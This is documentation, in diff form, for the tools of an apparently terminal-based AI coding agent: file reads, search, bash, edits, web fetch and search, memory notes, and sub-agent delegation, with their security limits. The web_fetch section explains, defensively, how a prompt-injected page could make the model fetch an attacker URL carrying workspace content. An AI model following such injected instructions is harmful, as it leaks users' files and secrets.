@@ -1,0 +1,282 @@
+# Tools
+
+The workspace boundary, how tools are registered and dispatched, and each tool's exact behavior and limits. Who answers an approval is in [approvals.md](approvals.md). [Reference index](../reference.md).
+
+## Tools and the workspace
+
+```sh
+mrpip                                     # tools on, workspace = current directory
+cd /path/to/project && mrpip              # another workspace
+mrpip --no-tools                          # text-only chat
+```
+
+Tools are on by default with the Responses protocol (the default
+`api = responses`); with `api = anthropic`, chat is text-only. The workspace
+is the **startup working directory**. It is pinned before settings are
+loaded. Starting mrpip in a directory gives the model read access to it (and
+approval-gated `bash`/`edit_file`), so start it where you mean to work.
+
+**Selected workspace data is sent to the remote inference provider:** successful
+file reads and directory listings enter tool results and subsequent requests.
+Choose a workspace whose contents you authorize sending, including hidden files
+such as `.env`, credentials, or keys. Reads need no per-call confirmation.
+The directory is a file-tool path boundary, **not a shell sandbox**.
+
+**Project instructions (#57):** with tools on, startup reads `AGENTS.md` (or
+`CLAUDE.md` if a directory has none) from the workspace and each parent up to
+the git root, plus `~/.mrpip/AGENTS.md` for rules across all projects, and adds
+them to the system prompt, nearest first, 32 KiB in total. Symlinked files and
+directories are skipped. They are read once, so restart after editing them.
+
+## Tool plumbing
+
+`src/tools.rs` provides schemars schemas, typed input deserialization, duplicate-safe
+registration, and sequential async dispatch with call-ID-matched structured outcomes.
+Cancellation is cooperative: handlers must observe the signal and finish cleanup;
+callers must await finalization rather than drop the dispatch future. Workspace
+configuration and a cancellable confirmation interface are provided, not a sandbox
+or terminal permission UI. Input structs should deny unknown fields; handlers must
+validate semantic constraints.
+
+`Agent::with_tools(ResponsesClient, model, max_tokens, registry, context)` explicitly
+connects a nonempty registry to the native loop. `Agent::new` stays text-only;
+Anthropic never advertises tools. Calls execute sequentially once, and assistant
+calls/results commit together before continuation. Native reasoning and output
+ordering survive replay. Malformed arguments, unknown names, denial/unavailable
+approval, and handler errors return JSON outcomes inside `function_call_output`,
+not success strings. Incomplete/truncated call replies never dispatch.
+
+For library cancellation, call `send_message_with_cancellation` with a fresh token,
+cancel that token, and **await the turn**. The token replaces the context's template
+token; dropping the turn during tool execution is not safe cancellation. Handlers
+must observe cancellation, finalize cleanup, and report partial/uncertain effects.
+The terminal follows this contract and reports interruption without claiming rollback.
+`send_message_with_events` adds a synchronous observer for intermediate text and
+per-call request/outcome events; the final response is still returned normally.
+These library events contain private data: consumers must filter before displaying
+or storing them. The terminal cancels on event-output failure and awaits tool/history
+finalization before returning the IO error.
+
+The binary registers `read_file`, `list_files`, `code_search`, `bash`, `edit_file`, `web_fetch`, `remember` and `delegate` (and `web_search` when it is `local`) unless tools are off (`--no-tools` or `api = anthropic`).
+
+## `read_file` boundary
+
+`read_file::register_read_file(registry, workspace)` pins the selected directory
+at registration. On Linux (kernel 5.6+), `rustix` exposes `openat2` so each lookup
+is resolved beneath that directory with **all symlinks forbidden**, including
+symlinks in the workspace path or its ancestors. Unsupported/blocked `openat2`
+fails closed; there is no canonicalize-then-open fallback. Only nonempty relative
+paths without `.`/`..` segments are accepted. Errors contain no requested or
+resolved filenames. No confirmation is required for this read-only capability.
+
+Only regular UTF-8 files up to **65,536 bytes** are returned. Oversized, binary,
+missing, or unreadable files produce recoverable errors, never partial content.
+The actual read is bounded as well as the metadata check. Linux `O_PATH` pins the
+inode without activating devices or blocking on FIFOs; after verifying its type,
+the tool reopens that still-live descriptor through trusted `/proc/self/fd`.
+Blocking IO runs off the async executor and is awaited on cancellation (kernel IO
+on a stalled filesystem is not guaranteed to stop promptly).
+
+This is a path-lookup boundary, **not a filesystem snapshot or OS sandbox**.
+The pinned workspace remains the same directory if renamed/replaced; context
+path changes do not retarget it. Concurrent writes can change returned content;
+renaming an already-open file cannot revoke that descriptor. Hard links and
+mounted files already reachable inside the workspace are readable. The host's
+mount namespace, `/proc`, and process fd table are trusted. Choose a workspace
+that contains only files you authorize sending to the inference endpoint.
+
+## `list_files` boundary
+
+`list_files::register_list_files(registry, workspace)` reuses `read_file`'s shared
+pinned Linux `openat2` policy in `src/workspace.rs`, including ancestor-symlink
+rejection and fail-closed behavior. Listing is read-only and needs no confirmation.
+The optional `path` defaults to `.` (workspace root). Other paths follow the same
+strict relative-path rules as `read_file`: no absolute paths, empty paths,
+`.`/`..` segments, doubled separators, or trailing separators. The selected path
+must be an accessible directory, never a symlink.
+
+Success returns `{"entries":[...],"truncated":false}`. Entries are relative to the
+**workspace root**, even for a subdirectory selection. The selected directory itself
+is omitted; descendants include empty directories with trailing `/`, hidden files,
+and regular files, sorted lexicographically. To keep root listings useful in built
+projects, `.git/`, `target/`, `node_modules/`, and `.venv/` are listed but their
+descendants are omitted at any depth. Explicitly select one as `path` to inspect it
+under the same limits. Other hidden directories remain recursive. This fixed
+exclusion rule is not gitignore support and does not grant extra authority.
+Symlinks (including internal, dangling, and cyclic links) and special files are
+skipped, never followed. Names must be UTF-8;
+unreadable directories, invalid names, or concurrent lookup failures return sanitized
+recoverable errors with **no partial entries** or external/resolved names.
+
+Work is bounded to **4,096 scanned entries** across all visited directories,
+including skipped symlinks/special files (but not unvisited artifact descendants),
+and **65,536 serialized output bytes**
+(including JSON escaping). Exceeding either limit returns an error with no entries;
+select a smaller subdirectory. There is **no silent truncation or arbitrary
+filesystem-order prefix**. Iterative traversal avoids stack recursion. Blocking IO
+runs off the async executor, checks cancellation between entries/directories, and
+is awaited before returning a read-only interruption with no listing. Stalled
+kernel filesystem IO still cannot be guaranteed to stop promptly. As with reads,
+this is not a snapshot: pinned descriptors survive rename, concurrent directory
+changes may cause errors or different results, and mount namespace/fd-table trust
+and the existing mount/hard-link caveats remain unchanged.
+
+## `code_search` (#18)
+
+`code_search(pattern, path?, file_type?, case_sensitive?)` runs ripgrep (`rg`,
+which must be on `PATH`) over the workspace and returns `path:line:text` lines,
+with paths relative to the workspace. It's read-only and isn't confirmed, like
+`read_file`. It's case-sensitive unless `case_sensitive` is `false`, and
+`file_type` is an rg type such as `rust` or `py`.
+- There's no shell. Each input is its own argument, and the pattern is passed as
+  `--regexp=…`, so a pattern can't become a flag. `--no-config` ignores
+  `RIPGREP_CONFIG_PATH`.
+- rg's working directory is the pinned workspace descriptor. A `path` goes
+  through the same symlink-free checks as `read_file`. rg's own walk skips
+  hidden, `.gitignore`d and binary files and never follows symlinks.
+- Lines are cut at 500 columns. Output is capped at 32 KiB of whole lines, with
+  `truncated` set when it hits the cap. The search times out after 30 seconds.
+- No matches is a success with `match_count: 0`. A bad regex, an unknown type or
+  a missing path is a recoverable error that includes rg's message.
+
+## `bash` (#14)
+
+Every call asks first; the prompt is described in [approvals.md](approvals.md#the-approval-prompt-14-15).
+
+An approved command runs as `bash -c` in the workspace with stdin closed and
+`MRPIP_API_KEY` removed from its environment, in its
+own process group, with a 300-second timeout. stdout and stderr are each capped at
+32768 bytes, and truncation is reported. The model gets `exit_code`, `signal`,
+`stdout` and `stderr` separately: exit 0 is `success`, anything else is `failed`
+(a missing exit code is never reported as 0). On timeout or Ctrl-C the whole
+process group is killed and reaped, and the result is `interrupted` with
+`side_effects_uncertain=true`. After a normal exit, leftover background jobs in
+the group are killed too, so `cmd &` daemons don't survive the call. A descendant
+that leaves the group (`setsid`) can escape; its pipes are abandoned after 2 seconds.
+
+**The workspace is the command's working directory, not a sandbox.** An approved
+command can read or change any path your user can, and reach the network. Review
+each command.
+
+## `edit_file` (#16)
+
+`edit_file(path, old_str, new_str)` replaces `old_str` only when it occurs
+**exactly once** in a UTF-8 file of up to 1 MiB. Zero or multiple matches, or
+identical strings, are errors and change nothing. An empty `old_str` creates a
+missing file only. It never overwrites an existing one, and the parent directory
+must already exist. Paths use the same pinned, symlink-free workspace rules as
+`read_file`.
+
+The checks run before you're asked, so you only approve edits that will apply.
+The prompt shows the path and a line diff of the exact old and new text: every
+old line once as `  ` (unchanged) or `- `, every new line once as `  ` or `+ `.
+A new file shows all its lines as `+ `. On a color terminal, `-` lines are red and
+`+` lines green. After approval:
+- If the file changed while the prompt was open, nothing is written.
+- An edit is written to a temp file next to the target, keeps the original
+  permissions, and is swapped in with one `rename`. That's the only mutation, so
+  the file is never half written. Other hard links keep the old content.
+- A create uses exclusive create, so a file or symlink that appeared meanwhile is
+  never clobbered.
+
+Denial, EOF and Ctrl-C at the prompt change nothing. A writer racing between the
+final check and the rename can still be lost. Editors that write without locking
+can't be fully excluded.
+
+## `web_fetch` (#59)
+
+`web_fetch(url)` reads one web page so the model can check current docs, release
+notes and versions instead of guessing. It's a plain GET from your machine: no
+search service, separate API key or search quota. It is available with tools
+on the Responses protocol; Anthropic chat remains text-only. It does not
+search: the model must know the URL, or find it with `web_search` (below).
+
+- **Asks first**, like `bash`: the exact URL is shown and fetched only on `y`.
+  It only reads, but a URL can carry data out (a prompt-injected page could ask
+  the model to fetch `https://attacker/?q=<workspace content>`), so approval is
+  the boundary. Approved fetches can reach any host your machine can, including
+  `localhost` and private networks.
+- Only `http`/`https`. Redirects are followed (the final URL is returned). 30 s
+  timeout, at most 2 MiB downloaded and 32 KiB of text returned (truncation is
+  reported).
+- HTML becomes Markdown via `htmd` (html5ever): headings, lists, code blocks
+  and inline `[text](url)` links kept, so the model can follow links and a
+  truncated page keeps its URLs; `<head>`, scripts, styles and footers dropped.
+  Text, JSON and XML are returned as-is; anything else is refused. A non-2xx status is a `failed` result that still carries the body.
+- Shows as `tool: web_fetch url="…"` then `result: ok (N bytes)` or
+  `result: failed (status=404)`. The page text appears only with `--verbose`,
+  and is in the session log like other tool results.
+
+## `web_search` (#54, #59)
+
+`web_search` (or `MRPIP_WEB_SEARCH`) is `off` (default), `local` or `hosted`.
+Either way it needs tools on (it follows `--no-tools` and `api = anthropic`),
+needs no approval since it only reads, and **queries leave your machine**: the
+model writes them, possibly from workspace content.
+
+- **`local`** adds mrpip's own `web_search(query)` tool, so it works with any
+  model on any provider. The query goes to [Exa](https://exa.ai)'s public
+  endpoint (`https://mcp.exa.ai/mcp`), which needs no API key. The model gets
+  the top 5 results (title, URL, excerpt), capped at 16 KiB, with a 30 s
+  timeout, and can read a full page with `web_fetch`.
+- **`hosted`** declares the provider's hosted `web_search` tool instead. The
+  provider runs the search; mrpip only replays the `web_search_call` items it
+  returns. Only some Responses servers run it. OpenAI's does; a server without
+  it may return an HTTP error, or may drop the tool silently (the OpenCode
+  router does), so the model answers without searching.
+
+Each search shows as `tool: web_search query="…"` and `result: ok` (or an
+error), counts in `/tools` and is logged like other tool calls.
+
+## Memory: `remember` and `/memory` (#60)
+
+There is no separate memory store: memory is the [project instruction files](#tools-and-the-workspace). The
+`remember(note, scope)` tool appends a dated line under a `## Notes` heading
+(added if missing):
+
+| Scope | File |
+|---|---|
+| `project` | `AGENTS.md` at the git root, or `CLAUDE.md` if that is the one the repo uses. Created as `AGENTS.md` if neither exists. Commit it like any other change. |
+| `user` | `~/.mrpip/AGENTS.md`, loaded in every project. |
+
+- **Always asks**, even with `--purr` or `--dangerously-purr`. The prompt names
+  the scope and the file, so a note headed for the wrong place can be refused.
+- It can only append. To fix or remove a note, edit the file.
+- A saved note is loaded from the file from the next session on.
+- `/memory` lists each loaded instruction file with its path, scope and
+  contents, read fresh from disk.
+
+## The crew: `delegate` (#76)
+
+Mr. Pip is the orchestrator: he talks to you and holds the plan. The `delegate`
+tool hands a task to one of four crew members, who works in a context of their
+own and sends back a report. What they read on the way never enters Mr. Pip's
+context; only the report does.
+
+| Name | Job | Starts with | Tools | Project instructions |
+|---|---|---|---|---|
+| `socks` | scout | a brief | `read_file`, `list_files`, `code_search`, `web_fetch` (and `web_search` when `local`) | yes |
+| `mittens` | worker | a brief | the scout's, plus `bash` and `edit_file` | yes |
+| `garfield` | critic | only the plan, spec or diff sent to it | same as `socks` | no |
+| `cheshire` | advisor | a question and the conversation as a plain-text transcript | none | yes |
+
+- **A brief** for `socks` or `mittens` has four fields, `goal`, `context`,
+  `done` and `report`. If any is empty the call is refused and nobody runs.
+- **Models:** each role uses `model` unless `model.socks`, `model.mittens`,
+  `model.garfield` or `model.cheshire` is set (env: `MRPIP_MODEL_SOCKS`, ...).
+  `model.summarize` does the same for `/compact`.
+- **Rules in code:** a crew member cannot delegate. It gets at most 40 requests
+  per delegation, then stops with "ran out of turns". Delegations run one at a
+  time, so there is never more than one writer. Approvals, `--purr`, workspace
+  checks and Esc/Ctrl-C work for the crew as for Mr. Pip. Nobody on the crew
+  has `remember`.
+- **A failure** (an API error, out of turns) comes back to Mr. Pip as a plain
+  error. Nothing is retried.
+- **On screen** the crew member's tool lines are nested under the delegation
+  and named, e.g. `socks: read_file path="src/main.rs"`. An approval prompt
+  for a crew member's action appears right under its tool line.
+- **In the session log** every event line has an `agent` field (`mrpip` or the
+  crew member's name), and each delegation ends with a `transcript` line
+  holding that crew member's whole history. `/usage` totals include the crew;
+  the context gauge counts Mr. Pip's own requests only.
+- The role prompts are `prompts/crew/<name>.md`, compiled in like the others.
